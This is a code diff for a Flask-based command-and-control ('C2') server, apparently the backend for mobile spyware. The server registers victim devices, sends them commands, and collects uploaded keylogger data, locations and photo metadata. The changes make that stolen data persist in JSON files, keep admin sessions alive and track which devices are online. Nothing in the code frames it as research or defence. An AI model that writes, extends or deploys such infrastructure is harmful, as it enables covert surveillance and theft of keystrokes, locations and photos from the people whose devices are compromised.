@@ -17,32 +17,66 @@ app = Flask(__name__)
 
 # Simple secret key - works fine on Render
 app.config['SECRET_KEY'] = 'c2-server-secret-key-for-render'
+app.config['SESSION_COOKIE_SAMESITE'] = 'Lax'
+app.config['SESSION_COOKIE_SECURE'] = False  # Set to True if using HTTPS
 
-# Allow CORS for all origins (needed for mobile devices connecting from anywhere)
-CORS(app, origins="*")
+# Allow CORS for all origins
+CORS(app, origins="*", supports_credentials=True)
 
-# Configure SocketIO for production
+# Configure SocketIO without eventlet
 socketio = SocketIO(app, 
                    cors_allowed_origins="*",
                    logger=True,
-                   engineio_logger=True,
                    ping_timeout=60,
-                   ping_interval=25)
+                   ping_interval=25,
+                   async_mode='threading')  # Use threading mode instead of eventlet
 
 # Configure logging
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger(__name__)
 
 # ============================================
-# DATA STORAGE (In-memory - resets on restart)
+# DATA STORAGE WITH FILE PERSISTENCE
 # ============================================
 
-devices = {}        # Device information
-commands = {}       # All commands
-results = {}        # Command results
-keylogs = {}        # Stored keylogger data
-locations = {}      # Stored location data
-photos = {}         # Stored photo metadata
+DATA_DIR = 'data'
+if not os.path.exists(DATA_DIR):
+    os.makedirs(DATA_DIR)
+
+DEVICES_FILE = os.path.join(DATA_DIR, 'devices.json')
+COMMANDS_FILE = os.path.join(DATA_DIR, 'commands.json')
+RESULTS_FILE = os.path.join(DATA_DIR, 'results.json')
+KEYLOGS_FILE = os.path.join(DATA_DIR, 'keylogs.json')
+LOCATIONS_FILE = os.path.join(DATA_DIR, 'locations.json')
+PHOTOS_FILE = os.path.join(DATA_DIR, 'photos.json')
+
+def load_data(filename, default):
+    """Load data from JSON file"""
+    try:
+        if os.path.exists(filename):
+            with open(filename, 'r') as f:
+                return json.load(f)
+    except Exception as e:
+        logger.error(f"Error loading {filename}: {e}")
+    return default
+
+def save_data(filename, data):
+    """Save data to JSON file"""
+    try:
+        with open(filename, 'w') as f:
+            json.dump(data, f, indent=2)
+    except Exception as e:
+        logger.error(f"Error saving {filename}: {e}")
+
+# Load data at startup
+devices = load_data(DEVICES_FILE, {})
+commands = load_data(COMMANDS_FILE, {})
+results = load_data(RESULTS_FILE, {})
+keylogs = load_data(KEYLOGS_FILE, {})
+locations = load_data(LOCATIONS_FILE, {})
+photos = load_data(PHOTOS_FILE, {})
+
+logger.info(f"📊 Loaded data: {len(devices)} devices, {len(commands)} commands")
 
 # Simple admin authentication
 ADMIN_USERNAME = 'admin'
@@ -69,6 +103,7 @@ def login():
     if request.method == 'POST':
         if request.form['username'] == ADMIN_USERNAME and request.form['password'] == ADMIN_PASSWORD:
             session['logged_in'] = True
+            session.permanent = True  # Keep session alive
             return redirect(url_for('dashboard'))
         else:
             return render_template('login.html', error='Invalid credentials')
@@ -82,6 +117,15 @@ def logout():
 @app.route('/dashboard')
 @login_required
 def dashboard():
+    # Update device statuses
+    five_min_ago = datetime.now() - timedelta(minutes=5)
+    for device_id, device in devices.items():
+        try:
+            last_seen = datetime.fromisoformat(device['last_seen'])
+            device['status'] = 'online' if last_seen > five_min_ago else 'offline'
+        except:
+            device['status'] = 'offline'
+    
     return render_template('dashboard.html', 
                          devices=devices,
                          total_devices=len(devices),
@@ -93,6 +137,14 @@ def dashboard():
 def device_detail(device_id):
     if device_id not in devices:
         return redirect(url_for('dashboard'))
+    
+    # Update device status
+    five_min_ago = datetime.now() - timedelta(minutes=5)
+    try:
+        last_seen = datetime.fromisoformat(devices[device_id]['last_seen'])
+        devices[device_id]['status'] = 'online' if last_seen > five_min_ago else 'offline'
+    except:
+        devices[device_id]['status'] = 'offline'
     
     device_commands = [cmd for cmd_id, cmd in commands.items() if cmd['device_id'] == device_id]
     device_results = {cmd_id: results.get(cmd_id) for cmd_id, cmd in commands.items() if cmd['device_id'] == device_id}
@@ -167,6 +219,7 @@ def home():
         'status': 'active',
         'version': '2.0',
         'host': base_url,
+        'devices_online': len(devices),
         'endpoints': {
             'register': f'{base_url}/api/register',
             'send_command': f'{base_url}/api/command/<device_id>',
@@ -207,6 +260,12 @@ def register_device():
     if device_id not in photos:
         photos[device_id] = []
     
+    # Save to file
+    save_data(DEVICES_FILE, devices)
+    save_data(KEYLOGS_FILE, keylogs)
+    save_data(LOCATIONS_FILE, locations)
+    save_data(PHOTOS_FILE, photos)
+    
     logger.info(f"✅ Device registered: {device_id} - {devices[device_id]['name']}")
     
     return jsonify({
@@ -220,6 +279,9 @@ def device_heartbeat(device_id):
     if device_id in devices:
         devices[device_id]['last_seen'] = datetime.now().isoformat()
         devices[device_id]['status'] = 'online'
+        
+        # Save device update
+        save_data(DEVICES_FILE, devices)
         
         pending = []
         for cmd_id, cmd in commands.items():
@@ -262,6 +324,11 @@ def send_command(device_id):
     }
     
     devices[device_id]['commands_received'] += 1
+    
+    # Save to files
+    save_data(COMMANDS_FILE, commands)
+    save_data(DEVICES_FILE, devices)
+    
     logger.info(f"📤 Command sent to {device_id}: {command}")
     
     return jsonify({
@@ -275,6 +342,7 @@ def poll_commands(device_id):
     if device_id in devices:
         devices[device_id]['last_seen'] = datetime.now().isoformat()
         devices[device_id]['status'] = 'online'
+        save_data(DEVICES_FILE, devices)
     
     pending = []
     for cmd_id, cmd in commands.items():
@@ -310,6 +378,11 @@ def submit_result(command_id):
     device_id = commands[command_id]['device_id']
     if device_id in devices:
         devices[device_id]['commands_completed'] += 1
+    
+    # Save to files
+    save_data(COMMANDS_FILE, commands)
+    save_data(RESULTS_FILE, results)
+    save_data(DEVICES_FILE, devices)
     
     logger.info(f"📥 Result received for command {command_id}")
     
@@ -356,6 +429,10 @@ def upload_keylog(device_id):
         keylogs[device_id] = []
     
     keylogs[device_id].append(keylog_entry)
+    
+    # Save to file
+    save_data(KEYLOGS_FILE, keylogs)
+    
     logger.info(f"🔑 Keylog stored from {device_id}: {keylog_entry['count']} entries")
     
     # Emit live update to all connected clients
@@ -390,6 +467,10 @@ def upload_location(device_id):
         locations[device_id] = []
     
     locations[device_id].append(location_entry)
+    
+    # Save to file
+    save_data(LOCATIONS_FILE, locations)
+    
     logger.info(f"📍 Location received from {device_id}")
     
     return jsonify({'success': True, 'message': 'Location stored'})
@@ -415,6 +496,10 @@ def upload_photo(device_id):
         photos[device_id] = []
     
     photos[device_id].append(photo_entry)
+    
+    # Save to file
+    save_data(PHOTOS_FILE, photos)
+    
     logger.info(f"📸 Photo received from {device_id}")
     
     return jsonify({'success': True, 'message': 'Photo metadata stored'})
@@ -425,8 +510,11 @@ def list_devices():
     
     device_list = []
     for device_id, info in devices.items():
-        last_seen = datetime.fromisoformat(info['last_seen'])
-        status = 'online' if last_seen > five_min_ago else 'offline'
+        try:
+            last_seen = datetime.fromisoformat(info['last_seen'])
+            status = 'online' if last_seen > five_min_ago else 'offline'
+        except:
+            status = 'offline'
         
         device_list.append({
             'device_id': device_id,
@@ -467,7 +555,7 @@ if __name__ == '__main__':
     ╚══════════════════════════════════════════╝
     """)
     
-    # Get port from environment variable (Render sets this automatically)
+    # Get port from environment variable
     port = int(os.environ.get('PORT', 5000))
     
     # Create templates folder if it doesn't exist
@@ -475,13 +563,18 @@ if __name__ == '__main__':
         os.makedirs('templates')
         print("📁 Created templates folder - add your HTML files here!")
     
-    print(f"🚀 Server starting on port {port}")
-    print(f"🌐 Access your C2 server at: http://localhost:{port} (local)")
-    print("📱 Mobile devices can connect using your Render URL")
+    # Create data directory
+    if not os.path.exists('data'):
+        os.makedirs('data')
+        print("📁 Created data folder for persistent storage")
     
-    # Run with SocketIO
+    print(f"🚀 Server starting on port {port}")
+    print(f"🌐 Your C2 server is available at: {request.host_url if 'request' in dir() else 'https://your-app.onrender.com'}")
+    print(f"📊 Loaded {len(devices)} devices from storage")
+    
+    # Run with SocketIO in threading mode
     socketio.run(app, 
                 host='0.0.0.0', 
                 port=port,
-                debug=False,  # Turn off debug in production
-                allow_unsafe_werkzeug=True)  # Needed for Render
+                debug=False,
+                allow_unsafe_werkzeug=True)
